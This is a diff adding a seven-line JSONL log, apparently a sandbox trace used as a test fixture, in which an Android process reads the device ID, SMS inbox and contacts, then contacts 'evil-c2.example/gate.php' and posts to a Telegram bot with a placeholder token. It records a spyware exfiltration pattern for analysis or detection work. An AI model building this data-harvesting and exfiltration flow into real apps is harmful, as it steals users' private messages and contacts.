@@ -1,0 +1,7 @@
+{"ts_utc": "2026-12-11T08:35:02Z", "category": "device_id", "api": "android.telephony.TelephonyManager.getDeviceId", "args": {}, "pid": 4312}
+{"ts_utc": "2026-12-11T08:35:03Z", "category": "sms", "api": "android.content.ContentResolver.query", "args": {"uri": "content://sms/inbox"}, "pid": 4312}
+{"ts_utc": "2026-12-11T08:35:03Z", "category": "contacts", "api": "android.content.ContentResolver.query", "args": {"uri": "content://com.android.contacts/data/phones"}, "pid": 4312}
+{"ts_utc": "2026-12-11T08:35:04Z", "category": "dns", "api": "java.net.InetAddress.getByName", "args": {"host": "evil-c2.example"}, "pid": 4312}
+{"ts_utc": "2026-12-11T08:35:04Z", "category": "network", "api": "java.net.URL.openConnection", "args": {"url": "http://evil-c2.example/gate.php"}, "pid": 4312}
+{"ts_utc": "2026-12-11T08:35:05Z", "category": "prefs", "api": "android.content.SharedPreferences$Editor.putString", "args": {"key": "bot_id", "value": "a1b2c3"}, "pid": 4312}
+{"ts_utc": "2026-12-11T08:35:07Z", "category": "network", "api": "okhttp3.OkHttpClient.newCall", "args": {"url": "https://api.telegram.org/bot123456:AAFakeTokenForFixture/sendMessage", "method": "POST"}, "pid": 4312}
